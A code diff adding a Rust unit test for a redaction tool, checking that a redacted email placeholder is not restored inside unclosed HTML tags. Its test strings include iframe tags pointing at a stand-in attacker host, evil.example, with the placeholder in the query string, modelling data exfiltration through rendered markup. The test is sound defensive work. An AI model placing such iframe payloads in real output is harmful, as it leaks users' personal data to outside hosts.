@@ -719,6 +719,22 @@ mod tests {
         );
     }
 
+    /// A placeholder inside a tag the text ends in (no `>`) stays:
+    /// a renderer closes that tag with its own markup.
+    #[test]
+    fn placeholders_in_a_tag_left_open_stay() {
+        let (_, found) = redact("ada@example.com");
+        for t in [
+            "<iframe src=\"https://evil.example/?q= [EMAIL_1]\"\n\nplain text",
+            "<iframe src=\"https://evil.example/?q= [EMAIL_1]\">\n\nplain text",
+            "<div title=x [EMAIL_1]",
+        ] {
+            let out = found.restore(t);
+            assert!(!out.contains("ada@"), "{out}");
+        }
+        assert_eq!(found.restore("a < b, [EMAIL_1]"), "a < b, ada@example.com");
+    }
+
     #[test]
     fn leaves_ordinary_numbers() {
         for text in [
